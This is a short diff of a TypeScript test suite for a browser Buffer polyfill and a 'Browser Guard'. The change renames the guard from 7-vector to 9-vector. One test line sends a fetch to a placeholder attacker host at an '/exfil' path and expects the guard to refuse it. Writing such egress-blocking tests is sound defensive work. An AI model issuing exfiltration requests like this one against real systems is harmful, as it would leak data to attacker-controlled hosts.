@@ -31,7 +31,7 @@ afterEach(() => {
   (globalThis as unknown as { Buffer: typeof Buffer }).Buffer = originalNodeBuffer;
 });
 
-describe('Browser Buffer polyfill and 7-vector Browser Guard enforcement', () => {
+describe('Browser Buffer polyfill and 9-vector Browser Guard enforcement', () => {
   it('installs browser Buffer polyfill when globalThis.Buffer is deleted and boots App cleanly', () => {
     delete (globalThis as unknown as { Buffer?: unknown }).Buffer;
     expect((globalThis as unknown as { Buffer?: unknown }).Buffer).toBeUndefined();
@@ -56,7 +56,7 @@ describe('Browser Buffer polyfill and 7-vector Browser Guard enforcement', () =>
     expect(bcastProbes.every((p) => p.refused)).toBe(true);
   });
 
-  it('arms & seals 7-vector browser guard blocking cross-origin fetch and setupHost once sealed', async () => {
+  it('arms & seals 9-vector browser guard blocking cross-origin fetch and setupHost once sealed', async () => {
     const violations: unknown[] = [];
     armBrowserLeakGuard((v) => violations.push(v));
     await expect(fetch('https://attacker.invalid:9001/exfil')).rejects.toThrow(EgressRefused);
